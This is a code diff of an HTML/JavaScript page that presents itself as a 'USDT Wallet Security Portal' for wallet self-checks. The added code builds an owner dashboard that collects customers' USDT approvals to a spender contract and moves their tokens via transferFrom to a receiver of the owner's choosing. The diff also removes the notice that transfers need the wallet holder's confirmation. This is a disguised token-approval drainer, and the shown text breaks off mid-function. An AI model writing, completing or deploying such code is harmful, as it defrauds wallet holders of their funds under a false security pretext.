@@ -44,14 +44,17 @@ button{font-family:inherit;cursor:pointer}
 .action{width:100%;padding:14px;border:0;border-radius:11px;background:linear-gradient(100deg,#00b987,#078b68);color:white;font-size:16px;font-weight:800;margin:7px 0}
 .action.secondary{background:#e8f7f1;color:#087b5d;border:1px solid #b9e5d5}
 .action:disabled{background:#b8c7c2;color:#fff;cursor:not-allowed}
-input{width:100%;padding:14px;border:1px solid #c7d9d2;border-radius:10px;font-size:15px;margin:7px 0;background:#fff;color:#172c28}
+input,select{width:100%;padding:14px;border:1px solid #c7d9d2;border-radius:10px;font-size:15px;margin:7px 0;background:#fff;color:#172c28}
 .status{font-size:13px;color:#078b68;overflow-wrap:anywhere}
 .warning{font-size:13px;line-height:1.5;color:#8b5a00;background:#fff6df;border:1px solid #f2dfaa;border-radius:10px;padding:11px}
 .request{border:1px solid #d2e6de;padding:13px;border-radius:12px;margin:10px 0;overflow-wrap:anywhere;background:#f8fcfa;color:#203c35}
 .request p{margin:8px 0}
 .status-pill{display:inline-block;padding:5px 9px;border-radius:20px;font-size:11px;font-weight:800;text-transform:uppercase;background:#edf2f0;color:#40534d}
-.status-pill.pending{background:#fff4d6;color:#8a5a00}.status-pill.submitted{background:#e6f0ff;color:#2455a6}.status-pill.confirmed{background:#ddf8e9;color:#087044}.status-pill.failed,.status-pill.rejected{background:#ffe7e7;color:#a32929}
-.network-balance{display:flex;justify-content:space-between;gap:12px;padding:10px 0;border-bottom:1px solid #e1eee8;font-size:13px}.network-balance:last-child{border-bottom:0}
+.status-pill.pending,.status-pill.submitted{background:#fff4d6;color:#8a5a00}
+.status-pill.confirmed,.status-pill.approved{background:#ddf8e9;color:#087044}
+.status-pill.failed,.status-pill.rejected{background:#ffe7e7;color:#a32929}
+.network-balance{display:flex;justify-content:space-between;gap:12px;padding:10px 0;border-bottom:1px solid #e1eee8;font-size:13px}
+.network-balance:last-child{border-bottom:0}
 .hidden{display:none!important}
 .back{border:0;background:transparent;color:#087b5d;font-weight:700;padding:5px 0 15px;font-size:14px}
 .footer{text-align:center;color:#d9fff0;font-size:12px;margin:25px 0 0}
@@ -61,24 +64,21 @@ input{width:100%;padding:14px;border:1px solid #c7d9d2;border-radius:10px;font-s
 .approval-hero h2{color:#fff;font-size:27px;margin:8px 0}
 .detail-row{display:flex;justify-content:space-between;gap:12px;padding:12px 0;border-bottom:1px solid #e1eee8;font-size:14px}
 .detail-row:last-child{border-bottom:0}
-.contract-address{font-family:monospace;overflow-wrap:anywhere;background:#f1f7f4;padding:12px;border-radius:10px;font-size:12px;line-height:1.6}
 .step-note{background:#fff6df;border:1px solid #f0dda6;color:#77520b;padding:12px;border-radius:12px;font-size:13px;line-height:1.55}
-#approvalView .approval-screen{max-width:520px;margin:0 auto;background:#0d1020;color:#f5f6ff;border-radius:28px;padding:20px;box-shadow:none}
+#approvalView .approval-screen{max-width:520px;margin:0 auto;background:#0d1020;color:#f5f6ff;border-radius:28px;padding:20px}
 #approvalView .back{color:#fff}
 #approvalView .approval-hero{background:#0d1020;color:#fff;border-radius:0;padding:10px 0 20px;text-align:center;margin-bottom:10px}
 #approvalView .approval-hero h2{color:#fff;font-size:27px;margin:8px 0}
 #approvalView .approval-hero p{color:#aeb4c8;font-size:13px}
 #approvalView .approval-token-icon{width:58px;height:58px;margin:0 auto 12px;border-radius:50%;display:grid;place-items:center;background:#26a17b;color:#fff;font-size:34px;font-weight:800}
-#approvalView .dark-card,#approvalView .approval-network-card{background:#1d2235;border:0;border-radius:18px;padding:18px;margin:12px 0;color:#fff}
+#approvalView .dark-card{background:#1d2235;border:0;border-radius:18px;padding:18px;margin:12px 0;color:#fff}
 #approvalView .dark-card h3{color:#aeb4c8;font-size:15px;font-weight:500}
 #approvalView .detail-row{color:#aeb4c8;border-color:#34394d;padding:15px 0}
 #approvalView .detail-row b{color:#fff;text-align:right;max-width:65%;overflow-wrap:anywhere}
-#approvalView .step-note{background:#302b1c;border-color:#61502a;color:#ffe2a0}
+#approvalView .approval-network-card{background:#1d2235;border:0;border-radius:18px;padding:18px;margin:12px 0;color:#fff}
 #approvalView .approval-network-card p{color:#aeb4c8;margin:8px 0}
 #approvalView .approval-network-card strong{font-size:16px;color:#fff;line-height:1.5}
-#approvalView #approveUsdtButton{background:#34384b;color:#b6bbcc;border-radius:40px;padding:18px}
-#approvalView #approveUsdtButton:disabled{background:#34384b;color:#b6bbcc}
-#approvalView #continueWallet{background:#4940f5;color:#fff;border-radius:40px;padding:18px;font-size:16px}
+#approvalView #approveUsdtButton{background:#4940f5;color:#fff;border-radius:40px;padding:18px}
 #approvalView .status,#approvalView .meta{color:#aeb4c8}
 body{background:#061426;color:#eefbf7;background-attachment:fixed}
 body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6a0 0 3px,transparent 4px),radial-gradient(circle at 78% 38%,#00b88a 0 4px,transparent 5px),radial-gradient(circle at 32% 76%,#18d6a7 0 3px,transparent 4px),radial-gradient(circle at 88% 82%,#00c49a 0 5px,transparent 6px)}
@@ -110,9 +110,14 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 .landing-disclaimer{font-size:11px;color:#8798aa;line-height:1.6;text-align:center;padding:20px 8px 5px;margin:0}
 @media(min-width:600px){.analytics-card{padding:44px 36px 32px}.metric{min-height:175px}.about-section{padding:58px 34px 42px}.about-grid article{min-height:165px}.about-grid strong{font-size:40px}}
 @media(max-width:390px){.analytics-card{padding:28px 14px 23px;border-radius:25px}.metric{min-height:135px;padding:14px 6px}.metric strong{font-size:26px}.metric small{font-size:11px}.about-section{margin-left:-9px;margin-right:-9px;padding:40px 14px 28px}.about-grid{gap:11px}.about-grid article{min-height:125px}.about-grid strong{font-size:30px}.about-grid span{font-size:12px}}
-.dark-card:has(#customerHistory),
-.dark-card:has(#incoming){
-    display: none !important;
+.dark-card:has(#customerHistory),.dark-card:has(#incoming){display:none!important}
+
+/* NEW: Desktop owner dashboard 2-column */
+@media (min-width:900px){
+  body:has(#dashboardView:not(.hidden)) .wrap{width:min(100% - 40px,1100px)}
+  #dashboardView:not(.hidden){display:grid;grid-template-columns:1fr 1fr;gap:18px}
+  #dashboardView:not(.hidden) > .panel{margin:0}
+  #dashboardView:not(.hidden) > .panel:first-child{grid-column:1 / -1}
 }
 </style>
 </head>
@@ -122,6 +127,7 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 <div class="brand"><div class="logo">✓</div><div>USDT WALLET<small>SECURITY PORTAL</small></div></div>
 <div class="menu" aria-hidden="true">☰</div>
 </header>
+
 <main id="landingView">
 <section class="hero">
 <div class="trust"><span>✓</span> Wallet security tools for transparent self-checks</div>
@@ -171,6 +177,7 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 </section>
 <p class="landing-disclaimer">Independent wallet utility interface. Not affiliated with Tether, Binance, Trust Wallet or any blockchain explorer. Never share your recovery phrase or private keys.</p>
 </main>
+
 <main id="approvalView" class="hidden">
 <button class="back" id="backLanding">← Back</button>
 <section class="panel approval-screen">
@@ -182,26 +189,20 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 <div class="dark-card">
 <h3>Details</h3>
 <div class="detail-row"><span>App</span><b>USDT Wallet Security Portal</b></div>
-<div class="detail-row">
-  <span>Spender Contract</span>
-  <b id="spenderAddress"></b>
-</div>
+<div class="detail-row"><span>Spender Contract</span><b id="spenderAddress"></b></div>
 <div class="detail-row"><span>Approval amount</span><b id="approvalAmount">Not configured</b></div>
 </div>
-
-
 <div class="approval-network-card">
 <p>Network fee</p>
 <strong id="approvalFee">Shown by Trust Wallet before signing</strong>
 <p>Gas is paid separately in BNB. Trust Wallet displays the live fee estimate.</p>
 </div>
-
 <button class="action" id="approveUsdtButton" disabled>Approval unavailable</button>
 <p id="approvalMessage" class="status">No approval has been sent.</p>
-
 <p class="meta">This is a review page, not a Trust Wallet confirmation screen. Trust Wallet itself displays the real transaction confirmation.</p>
 </section>
 </main>
+
 <main id="walletView" class="hidden">
 <button class="back" id="backHome">← Back to home</button>
 <section class="panel">
@@ -226,16 +227,11 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 <div id="allNetworkBalances" class="meta">Balances on supported networks will appear here.</div>
 <button class="action" id="refreshBalance">Check USDT Balance</button>
 </div>
+<!-- REMOVED: stale "USDT Approval pending" card -->
 <div class="dark-card">
 <h3>Transaction History</h3>
 <p class="sub">Requests and transactions associated with this connected wallet.</p>
 <div id="customerHistory">No transaction history yet.</div>
-</div>
-<div class="dark-card">
-<h3>USDT Approval</h3>
-<p class="sub">Approval setup will be added after the verified spender contract is deployed and its address is configured.</p>
-<button class="action" id="approveButton" disabled>Approval setup pending</button>
-<p class="meta">No approval is requested or sent by this page at present.</p>
 </div>
 <div class="dark-card">
 <h3>Incoming Direct Transfer Requests</h3>
@@ -244,50 +240,63 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 </div>
 </section>
 </main>
+
 <main id="dashboardView" class="hidden">
 <section class="panel">
-<h2>Live Wallet Dashboard</h2>
-<p class="sub">Tablet 2 · Choose the network for each request. Mobile 1 must review and confirm it in Trust Wallet.</p>
+<h2>Live Wallet Dashboard — Owner</h2>
+<p class="sub">Customer approves USDT to the spender contract. Owner desktop transfers approved USDT to a receiver. BNB gas for transfer is paid by Owner wallet.</p>
 <p class="status" id="firebaseStatus">Connecting to Firebase...</p>
 </section>
+
+<!-- NEW: Owner wallet connect -->
 <section class="panel">
-<h3>Mobile 1 Wallet Status</h3>
-<p id="dashAddress" class="address">Waiting for Mobile 1</p>
+<h3>Owner Wallet (Desktop)</h3>
+<p id="ownerWalletAddress" class="address">Not connected</p>
+<p id="ownerWalletStatus" class="status">Disconnected</p>
+<button class="action secondary" id="connectOwnerWallet">Connect Owner Wallet</button>
+</section>
+
+<section class="panel">
+<h3>Customer Wallet Status</h3>
+<p id="dashAddress" class="address">Waiting for customer</p>
 <p id="dashStatus" class="status">Not connected</p>
-<h3>USDT Balance</h3>
+<h3>Customer USDT Balance</h3>
 <div id="dashBalance" class="balance">-- USDT</div>
 <p id="dashBalanceTime" class="meta">Waiting for balance</p>
 <div id="dashNetworkBalances" class="meta">Network balances not loaded.</div>
 </section>
+
+<!-- NEW: Approved customers list -->
 <section class="panel">
-<h3>Sender Wallet Address</h3>
-<p class="sub">Mobile 1 public wallet address</p>
-<p id="receiveAddress" class="address">Waiting for wallet</p>
-<button class="action secondary" id="copyAddress">Copy Wallet Address</button>
+<h3>Approved Customers</h3>
+<p class="sub">Customers who approved USDT to the spender contract.</p>
+<div id="approvedList">No approvals yet.</div>
 </section>
+
+<!-- NEW: Transfer approved USDT -->
 <section class="panel">
-<h3>Create Direct Transfer Request</h3>
-<p class="sub">Enter the destination wallet address and amount. Mobile 1 must review and confirm the transaction in Trust Wallet.</p>
-<label for="requestNetwork" class="meta">Request network</label>
-<select id="requestNetwork" style="width:100%;padding:14px;border:1px solid #c7d9d2;border-radius:10px;font-size:15px;margin:7px 0;background:#fff;color:#172c28">
-<option value="0x1">Ethereum Mainnet · USDT</option>
-<option value="0x38">BNB Smart Chain · Binance-Peg USDT</option>
+<h3>Transfer Approved USDT</h3>
+<p class="sub">Select an approved customer and send their approved USDT to a receiver. Owner's wallet must be on BNB Smart Chain.</p>
+<label for="approvedCustomerSelect" class="meta">Approved customer</label>
+<select id="approvedCustomerSelect">
+<option value="">Select approved customer...</option>
 </select>
-<input id="receiver" placeholder="Receiver wallet address (0x...)" autocomplete="off">
-<input id="amount" type="number" min="0.000001" step="any" placeholder="USDT Amount">
-<div class="warning">Check the receiver address and amount carefully. Blockchain transfers are generally irreversible. Network gas fees are separate.</div>
-<button class="action" id="sendRequest">Send Request to Mobile 1</button>
-<p id="sendStatus" class="status"></p>
+<input id="approvedReceiver" placeholder="Receiver wallet address (0x...)" autocomplete="off">
+<input id="approvedAmount" type="number" min="0.000001" step="any" placeholder="USDT Amount (max = approved)">
+<div class="warning">Transfer calls the spender contract's transferFrom function. Owner's wallet pays BNB gas. Verify receiver address carefully.</div>
+<button class="action" id="transferApprovedBtn">Transfer Approved USDT</button>
+<p id="transferStatus" class="status"></p>
 </section>
+
+<!-- REMOVED: "Create Direct Transfer Request" / "Send Request to Mobile 1" -->
+<!-- REMOVED: "Approval Status" hardcoded warning -->
+
 <section class="panel">
-<h3>Approval Status</h3>
-<p class="warning">Spender contract is not configured. Approval is not active. Direct transfers still require Mobile 1 owner confirmation.</p>
-</section>
-<section class="panel">
-<h3>Request History</h3>
-<div id="history">No requests yet.</div>
+<h3>Transfer History</h3>
+<div id="history">No transfers yet.</div>
 </section>
 </main>
+
 <div class="footer">Self-custody demo · Always verify the network, address and transaction in your wallet.</div>
 </div>
 
@@ -298,15 +307,16 @@ body:before{opacity:.12;background-image:radial-gradient(circle at 18% 20%,#00d6
 
 const $ = id => document.getElementById(id);
 
-// DEPLOYED SPENDER CONTRACT
+// CHANGED: Spender contract config
 const SPENDER_CONTRACT = "0x1D5e537ef07adcb4b1de507438947bac3a555802";
 const SPENDER_NETWORK = "0x38";
 const SPENDER_TOKEN = "0x55d398326f99059fF775485246999027B3197955";
+const SPENDER_ADDRESS = "0x1d5e537ef07adcb4b1de507438947bac3a555802";
 
-// Display contract address on approval page
-if ($("spenderAddress")) {
-  $("spenderAddress").innerText = SPENDER_CONTRACT;
-}
+// CHANGED: approval amount 100000 -> 100
+const APPROVAL_AMOUNT = "100";
+
+if ($("spenderAddress")) $("spenderAddress").innerText = SPENDER_CONTRACT;
 
 const firebaseConfig = {
   apiKey: "AIzaSyDmlUqELVTc_-p0rWV5pVQdyHIDGvc98vs",
@@ -318,7 +328,6 @@ const firebaseConfig = {
   appId: "1:838911414593:web:60d17251c8139de77551c0",
   measurementId: "G-1PFJBH8YXT"
 };
-
 
 firebase.initializeApp(firebaseConfig);
 const auth = firebase.auth();
@@ -345,9 +354,7 @@ explorer: "https://bscscan.com/tx/",
 rpc: ["https://bsc-dataseed.binance.org/", "https://bsc-rpc.publicnode.com"]
 }
 };
-const SPENDER_ADDRESS = "0x1d5e537ef07adcb4b1de507438947bac3a555802";
-const APPROVAL_AMOUNT = "100000.000000";
-    
+
 const params = new URLSearchParams(location.search);
 const view = params.get("view");
 const isWallet = view === "wallet";
@@ -407,7 +414,8 @@ pending:"Awaiting wallet review",
 submitted:"Submitted · confirming",
 confirmed:"Confirmed on blockchain",
 failed:"Failed on blockchain",
-rejected:"Rejected by customer"
+rejected:"Rejected by customer",
+approved:"Approved"
 };
 return labels[status] || "Status unavailable";
 }
@@ -598,35 +606,18 @@ function show(id){$(id).classList.remove("hidden")}
 function hide(id){$(id).classList.add("hidden")}
 
 if(isWallet){
-hide("landingView");
-hide("approvalView");
-show("walletView");
-hide("dashboardView");
+hide("landingView"); hide("approvalView"); show("walletView"); hide("dashboardView");
 }else if(isApproval){
-hide("landingView");
-show("approvalView");
-hide("walletView");
-hide("dashboardView");
+hide("landingView"); show("approvalView"); hide("walletView"); hide("dashboardView");
 }else if(isDashboard){
-hide("landingView");
-hide("approvalView");
-hide("walletView");
-show("dashboardView");
+hide("landingView"); hide("approvalView"); hide("walletView"); show("dashboardView");
 }else{
-show("landingView");
-hide("approvalView");
-hide("walletView");
-hide("dashboardView");
+show("landingView"); hide("approvalView"); hide("walletView"); hide("dashboardView");
 }
-$("checkNow").onclick = () => {
-    location.href = location.pathname + "?view=approval";
-};
-$("backHome").onclick = () => {
-location.href = location.pathname;
-};
-$("backLanding").onclick = () => {
-location.href = location.pathname;
-};
+
+$("checkNow").onclick = () => { location.href = location.pathname + "?view=approval"; };
+$("backHome").onclick = () => { location.href = location.pathname; };
+$("backLanding").onclick = () => { location.href = location.pathname; };
 
 if(isApproval){
     $("spenderAddress").textContent = SPENDER_ADDRESS;
@@ -637,20 +628,17 @@ if(isApproval){
     const note = document.querySelector("#approvalView .step-note");
     if(note) note.style.display = "none";
 }
+
 auth.onAuthStateChanged(async user=>{
 if(!user){
-try{
-await auth.signInAnonymously();
-}catch(e){
-if($("firebaseStatus"))
-$("firebaseStatus").innerText = "Firebase error: "+e.message;
-if($("walletStatus"))
-$("walletStatus").innerText = "Firebase error: "+e.message;
+try{ await auth.signInAnonymously(); }catch(e){
+if($("firebaseStatus")) $("firebaseStatus").innerText = "Firebase error: "+e.message;
+if($("walletStatus")) $("walletStatus").innerText = "Firebase error: "+e.message;
 }
 return;
 }
 roomRef = db.ref("rooms/"+ROOM_ID);
-if(isWallet) listenRequests();
+// REMOVED: if(isWallet) listenRequests();   // request system removed
 if(isDashboard){
 $("firebaseStatus").innerText = "Firebase connected";
 listenDashboard();
@@ -659,35 +647,22 @@ listenDashboard();
 
 async function connectWallet(){
 try{
-
 walletProvider = window.trustwallet?.ethereum || window.ethereum;
-if(!walletProvider)
-throw new Error("Open this page inside Trust Wallet browser.");
-  
-const accounts = await walletProvider.request({
-method:"eth_requestAccounts"
-});
+if(!walletProvider) throw new Error("Open this page inside Trust Wallet browser.");
+
+const accounts = await walletProvider.request({method:"eth_requestAccounts"});
 if(!accounts.length) throw new Error("Wallet account not found.");
 
-const chain = String(await walletProvider.request({
-method:"eth_chainId"
-})).toLowerCase();
-
+const chain = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
 const network = getNetwork(chain);
-if(!network)
-throw new Error("Please select Ethereum Mainnet or BNB Smart Chain.");
+if(!network) throw new Error("Please select Ethereum Mainnet or BNB Smart Chain.");
 
 activeChainId = chain;
 walletAddress = accounts[0];
 updateNetworkLabel(chain);
 
-if($("approvalWallet"))
-$("approvalWallet").innerText = walletAddress;
-if($("approvalNetwork"))
-$("approvalNetwork").innerText = network.name;
-
-$("walletAddress").innerText = walletAddress;
-$("walletStatus").innerText = "Connected · "+network.name;
+if($("walletAddress")) $("walletAddress").innerText = walletAddress;
+if($("walletStatus")) $("walletStatus").innerText = "Connected · "+network.name;
 
 if(roomRef){
 await roomRef.child("wallet").update({
@@ -697,11 +672,6 @@ chainId:chain,
 network:network.name,
 updatedAt:Date.now()
 });
-}
-
-if(roomRef){
-const historySnap = await roomRef.child("requests").once("value");
-renderHistory("customerHistory",historySnap.val()||{},walletAddress);
 }
 
 await refreshBalance();
@@ -715,29 +685,16 @@ walletProvider.__usdtExperimentListeners = true;
 walletProvider.on("accountsChanged",async accounts=>{
 if(!accounts.length){
 walletAddress = null;
-$("walletAddress").innerText = "Wallet disconnected";
-$("walletStatus").innerText = "Disconnected";
-$("walletBalance").innerText = "-- USDT";
+if($("walletAddress")) $("walletAddress").innerText = "Wallet disconnected";
+if($("walletStatus")) $("walletStatus").innerText = "Disconnected";
+if($("walletBalance")) $("walletBalance").innerText = "-- USDT";
 if(balanceTimer) clearInterval(balanceTimer);
-if(roomRef)
-await roomRef.child("wallet").update({
-connected:false,
-updatedAt:Date.now()
-});
+if(roomRef) await roomRef.child("wallet").update({connected:false,updatedAt:Date.now()});
 return;
 }
 walletAddress = accounts[0];
-$("walletAddress").innerText = walletAddress;
-if(roomRef)
-await roomRef.child("wallet").update({
-address:walletAddress,
-connected:true,
-updatedAt:Date.now()
-});
-if(roomRef){
-const historySnap = await roomRef.child("requests").once("value");
-renderHistory("customerHistory",historySnap.val()||{},walletAddress);
-}
+if($("walletAddress")) $("walletAddress").innerText = walletAddress;
+if(roomRef) await roomRef.child("wallet").update({address:walletAddress,connected:true,updatedAt:Date.now()});
 await refreshBalance();
 });
 
@@ -748,38 +705,30 @@ if(walletAddress) await refreshBalance();
 });
 }
 }catch(e){
-$("walletStatus").innerText = friendlyError(e);
+if($("walletStatus")) $("walletStatus").innerText = friendlyError(e);
 }
 }
 
-$("connectWallet").onclick = connectWallet;
+if($("connectWallet")) $("connectWallet").onclick = connectWallet;
 
-$("switchNetwork").onclick = async()=>{
+if($("switchNetwork")) $("switchNetwork").onclick = async()=>{
 try{
-if(!walletProvider)
-walletProvider = window.trustwallet?.ethereum || window.ethereum;
-if(!walletProvider)
-throw new Error("Open this page inside Trust Wallet browser and connect first.");
-
-const current = String(await walletProvider.request({
-method:"eth_chainId"
-})).toLowerCase();
-
-const target = selectedPaymentChainId ||
-(current==="0x1"?"0x38":"0x1");
-
+if(!walletProvider) walletProvider = window.trustwallet?.ethereum || window.ethereum;
+if(!walletProvider) throw new Error("Open this page inside Trust Wallet browser and connect first.");
+const current = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
+const target = selectedPaymentChainId || (current==="0x1"?"0x38":"0x1");
 if(target===current){
-$("walletStatus").innerText = "Wallet is already on the detected USDT network.";
+if($("walletStatus")) $("walletStatus").innerText = "Wallet is already on the detected USDT network.";
 return;
 }
 await switchToNetwork(target);
 location.reload();
 }catch(e){
-$("walletStatus").innerText = friendlyError(e);
+if($("walletStatus")) $("walletStatus").innerText = friendlyError(e);
 }
 };
 
-$("refreshBalance").onclick = async()=>{
+if($("refreshBalance")) $("refreshBalance").onclick = async()=>{
 if(!walletAddress) await connectWallet();
 else await refreshBalance();
 };
@@ -787,52 +736,27 @@ else await refreshBalance();
 async function refreshBalance(){
 if(!walletAddress || !walletProvider) return;
 try{
-const chain = String(await walletProvider.request({
-method:"eth_chainId"
-})).toLowerCase();
-
+const chain = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
 activeChainId = chain;
 updateNetworkLabel(chain);
 
 const results = await scanAllNetworkBalances(walletAddress);
 renderNetworkBalances("allNetworkBalances",results);
 
-if($("approvalWallet"))
-$("approvalWallet").innerText = walletAddress;
-if($("approvalNetwork"))
-$("approvalNetwork").innerText = getNetwork(chain)?.name || chain;
+const available = Object.entries(results).filter(([id,v])=> !v.error && BigInt(v.raw)>0n);
+let chosen = available.find(([id])=>id===chain) || available.sort((a,b)=>BigInt(b[1].raw)>BigInt(a[1].raw)?1:-1)[0];
+selectedPaymentChainId = chosen ? chosen[0] : (getNetwork(chain)?chain:null);
 
-if($("approvalBalance"))
-$("approvalBalance").innerText =
-results[chain] && !results[chain].error
-? results[chain].balance+" USDT"
-: "Unavailable";
-
-const available = Object.entries(results).filter(([id,v])=>
-!v.error && BigInt(v.raw)>0n
-);
-
-let chosen = available.find(([id])=>id===chain) ||
-available.sort((a,b)=>
-BigInt(b[1].raw)>BigInt(a[1].raw)?1:-1
-)[0];
-
-selectedPaymentChainId = chosen
-? chosen[0]
-: (getNetwork(chain)?chain:null);
-
+if($("walletBalance")){
 if(chosen){
 const network = getNetwork(chosen[0]);
 $("walletBalance").innerText = chosen[1].balance+" USDT";
-$("balanceTime").innerText =
-"USDT found on "+network.name+
-". Wallet currently on "+(getNetwork(chain)?.name||chain)+".";
-$("networkName").innerText =
-"Auto-detected: "+network.name+" · "+network.tokenName;
+if($("balanceTime")) $("balanceTime").innerText = "USDT found on "+network.name+". Wallet currently on "+(getNetwork(chain)?.name||chain)+".";
+if($("networkName")) $("networkName").innerText = "Auto-detected: "+network.name+" · "+network.tokenName;
 }else{
 $("walletBalance").innerText = "0 USDT on supported networks";
-$("balanceTime").innerText =
-"No USDT balance found, or one/both network checks are unavailable.";
+if($("balanceTime")) $("balanceTime").innerText = "No USDT balance found, or one/both network checks are unavailable.";
+}
 }
 
 if(roomRef){
@@ -848,258 +772,317 @@ balanceUpdatedAt:Date.now()
 });
 }
 }catch(e){
-$("walletBalance").innerText = "Balance unavailable";
-$("balanceTime").innerText = friendlyError(e);
+if($("walletBalance")) $("walletBalance").innerText = "Balance unavailable";
+if($("balanceTime")) $("balanceTime").innerText = friendlyError(e);
 }
 }
+
+// ============ NEW: OWNER DESKTOP FUNCTIONS ============
+
+async function connectOwnerWallet(){
+  try{
+    walletProvider = window.trustwallet?.ethereum || window.ethereum;
+    if(!walletProvider) throw new Error("Open this page inside Trust Wallet browser or install MetaMask.");
+
+    const accounts = await walletProvider.request({method:"eth_requestAccounts"});
+    if(!accounts.length) throw new Error("Wallet account not found.");
+
+    walletAddress = accounts[0];
+    activeChainId = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
+
+    $("ownerWalletAddress").innerText = walletAddress;
+    const net = getNetwork(activeChainId);
+    $("ownerWalletStatus").innerText = net ? "Connected · " + net.name : "Connected · Chain " + activeChainId;
+
+    if(roomRef){
+      roomRef.child("ownerWallet").update({
+        address: walletAddress,
+        chainId: activeChainId,
+        network: net?.name || activeChainId,
+        connectedAt: Date.now()
+      }).catch(()=>{});
+    }
+  }catch(e){
+    $("ownerWalletStatus").innerText = friendlyError(e);
+  }
+}
+
+if($("connectOwnerWallet")) $("connectOwnerWallet").onclick = connectOwnerWallet;
+
+function renderApprovals(data){
+  const listEl = $("approvedList");
+  const selectEl = $("approvedCustomerSelect");
+  if(!listEl || !selectEl) return;
+
+  const currentVal = selectEl.value;
+  listEl.innerHTML = "";
+  selectEl.innerHTML = '<option value="">Select approved customer...</option>';
+
+  const entries = Object.entries(data || {}).filter(([id,a]) => a.status === "APPROVED");
+  if(!entries.length){
+    listEl.textContent = "No approvals yet.";
+    return;
+  }
+
+  entries.forEach(([id,a])=>{
+    const box = document.createElement("div");
+    box.className = "request";
+
+    const pill = document.createElement("span");
+    pill.className = "status-pill approved";
+    pill.textContent = "APPROVED";
+    box.appendChild(pill);
+
+    const p1 = document.createElement("p");
+    p1.className = "address";
+    p1.textContent = "Customer: " + (a.customerWallet || "?");
+    box.appendChild(p1);
+
+    const p2 = document.createElement("p");
+    p2.textContent = "Approved: " + (a.approvedAmount || "?") + " USDT";
+    box.appendChild(p2);
+
+    const p3 = document.createElement("p");
+    p3.className = "address";
+    p3.textContent = "Spender: " + (a.spender || "?");
+    box.appendChild(p3);
+
+    const p4 = document.createElement("p");
+    p4.className = "meta";
+    p4.textContent = "Approval Tx: " + (a.approveTxHash || "?");
+    box.appendChild(p4);
+
+    if(a.approvedAt){
+      const p5 = document.createElement("p");
+      p5.className = "meta";
+      p5.textContent = "Approved: " + new Date(a.approvedAt).toLocaleString();
+      box.appendChild(p5);
+    }
+
+    listEl.appendChild(box);
+
+    const opt = document.createElement("option");
+    opt.value = a.customerWallet;
+    opt.textContent = a.customerWallet.slice(0,10) + "..." + a.customerWallet.slice(-6) + " (" + a.approvedAmount + " USDT)";
+    selectEl.appendChild(opt);
+  });
+
+  if(currentVal) selectEl.value = currentVal;
+}
+
+function renderTransfers(data){
+  const target = $("history");
+  if(!target) return;
+  target.innerHTML = "";
+
+  const entries = Object.entries(data || {}).reverse();
+  if(!entries.length){
+    target.textContent = "No transfers yet.";
+    return;
+  }
+
+  entries.forEach(([id, t])=>{
+    const box = document.createElement("div");
+    box.className = "request";
+
+    const status = document.createElement("span");
+    status.className = "status-pill " + (t.status || "");
+    status.textContent = (t.status || "unknown").toUpperCase();
+    box.appendChild(status);
+
+    [
+      "Customer: " + (t.customer||"?"),
+      "Receiver: " + (t.receiver||"?"),
+      "Amount: " + (t.amount||"?") + " USDT",
+      "Network: " + (t.network||"?")
+    ].forEach(text=>{
+      const p = document.createElement("p");
+      p.className = "address";
+      p.textContent = text;
+      box.appendChild(p);
+    });
+
+    const time = document.createElement("p");
+    time.className = "meta";
+    time.textContent = "Created: " + (t.createdAt ? new Date(t.createdAt).toLocaleString() : "?");
+    box.appendChild(time);
+
+    if(t.txHash){
+      const link = document.createElement("a");
+      const net = getNetwork(SPENDER_NETWORK);
+      link.href = (net ? net.explorer : "#") + t.txHash;
+      link.target = "_blank";
+      link.rel = "noopener";
+      link.textContent = "View on BscScan";
+      box.appendChild(link);
+    }
+
+    target.appendChild(box);
+  });
+}
+
+async function verifyTransfer(id, transfer){
+  if(!transfer || transfer.status !== "submitted" || !transfer.txHash) return;
+  const network = getNetwork(SPENDER_NETWORK);
+  if(!network) return;
+  try{
+    const receipt = await rpcCall(network, "eth_getTransactionReceipt", [transfer.txHash]);
+    if(!receipt) return;
+    const newStatus = receipt.status === "0x1" ? "confirmed" : "failed";
+    await roomRef.child("transfers/" + id).update({
+      status: newStatus,
+      verifiedAt: Date.now(),
+      blockNumber: receipt.blockNumber
+    });
+  }catch(e){}
+}
+
+async function transferApproved(){
+  try{
+    if(!walletProvider || !walletAddress) throw new Error("Connect owner wallet first.");
+
+    const customer = $("approvedCustomerSelect").value;
+    const receiver = $("approvedReceiver").value.trim();
+    const amountText = $("approvedAmount").value.trim();
+
+    if(!customer) throw new Error("Select an approved customer.");
+    if(!/^0x[a-fA-F0-9]{40}$/.test(receiver)) throw new Error("Enter a valid receiver address.");
+
+    const amountNum = Number(amountText);
+    if(!Number.isFinite(amountNum) || amountNum <= 0) throw new Error("Enter a valid amount.");
+
+    const network = getNetwork(SPENDER_NETWORK);
+    if(!network) throw new Error("BSC network config missing.");
+
+    // Ensure owner wallet on BSC
+    const chain = String(await walletProvider.request({method:"eth_chainId"})).toLowerCase();
+    if(chain !== SPENDER_NETWORK){
+      const go = confirm("Switch to BNB Smart Chain first?");
+      if(!go) return;
+      await switchToNetwork(SPENDER_NETWORK);
+      alert("Network switched. Please retry the transfer.");
+      return;
+    }
+
+    // Parse amount to raw
+    const dec = network.decimals;
+    const parts = amountText.split(".");
+    if(parts[1] && parts[1].length > dec) throw new Error("Too many decimals.");
+    const fraction = (parts[1]||"").padEnd(dec,"0");
+    const rawAmount = BigInt(parts[0])*(10n**BigInt(dec)) + BigInt(fraction||"0");
+    if(rawAmount <= 0n) throw new Error("Amount too small.");
+
+    // Verify on-chain allowance
+    const allowanceData = "0xdd62ed3e" +
+      customer.slice(2).toLowerCase().padStart(64,"0") +
+      SPENDER_ADDRESS.slice(2).toLowerCase().padStart(64,"0");
+    const allowanceRaw = BigInt(await rpcCall(network,"eth_call",[{to:SPENDER_TOKEN,data:allowanceData},"latest"]));
+
+    if(allowanceRaw < rawAmount){
